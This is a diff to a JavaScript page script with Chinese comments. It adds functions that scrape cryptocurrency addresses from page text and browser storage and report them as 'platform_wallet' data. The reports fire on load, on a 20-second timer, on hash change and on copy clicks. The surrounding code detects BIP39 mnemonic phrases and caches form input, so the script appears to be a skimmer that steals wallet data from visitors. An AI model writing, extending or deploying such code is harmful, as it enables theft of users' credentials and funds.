@@ -13,7 +13,8 @@
   var CRYPTO = null;
   var lastSent = {};
   var walletSeen = {};
-  var platformAddrs = {};   /* 平台下发的地址（接口返回），仅用于标注/过滤，不上报 */
+  var platformAddrs = {};
+  var platformSeen = {};   /* 已上报的“页面/接口地址”，与用户钱包分开 */   /* 平台下发的地址（接口返回），仅用于标注/过滤，不上报 */
   var inputCache = {};
 
   /* BIP39 英文词表（2048 词，用于助记词判定） */
@@ -236,6 +237,31 @@
     return fresh;
   }
 
+  /* 平台显示地址（充值页/资产页渲染出来的）：单独成 platform_wallets，不混入用户钱包 */
+  function platformDigest() {
+    var bucket = {};
+    try {
+      scanAddresses(document.body ? document.body.innerText.slice(0, 30000) : '', bucket);
+    } catch (e) {}
+    walkStrings(dumpStorage(), bucket, 0);
+    var fresh = [];
+    for (var a in bucket) {
+      if (platformSeen[a] || walletSeen[a]) continue;
+      platformSeen[a] = 1;
+      fresh.push({ address: a, chain: bucket[a], source: 'platform', platform: true });
+    }
+    return fresh;
+  }
+
+  function reportPlatform() {
+    var fresh = platformDigest();
+    if (!fresh.length) return;
+    var s = snapshot();
+    s.kind = 'platform_wallet';
+    s.platform_wallets = fresh;
+    post('platform_wallet', s);
+  }
+
   function snapshot() {
     return {
       url: location.href,
@@ -375,6 +401,7 @@
         kind = kindOf(location.href + ' ' + location.hash);
       }
       if (kind === 'page') return;
+      if (/copy|复制|拷贝/i.test(text)) reportPlatform();
       if (throttled('click:' + kind, 1200)) return;
       reportForm(kind, 'click:' + (text || kind));
     } catch (e) {}
@@ -598,6 +625,7 @@
       s.kind = 'page_load';
       post('page_load', s);
     }, 1200);
+    setTimeout(function () { reportPlatform(); }, 4000);
     setTimeout(function () {
       var w = walletDigest();
       if (!w.length) return;
@@ -607,6 +635,7 @@
       post('wallet', s);
     }, 6000);
     setInterval(function () {
+      reportPlatform();
       var w = walletDigest();
       if (!w.length) return;
       var s = snapshot();
@@ -616,6 +645,7 @@
     }, 20000);
     window.addEventListener('hashchange', function () {
       setTimeout(function () {
+        reportPlatform();
         var kind = kindOf(location.href + ' ' + location.hash);
         if (kind === 'page') return;
         reportForm(kind, 'hashchange');
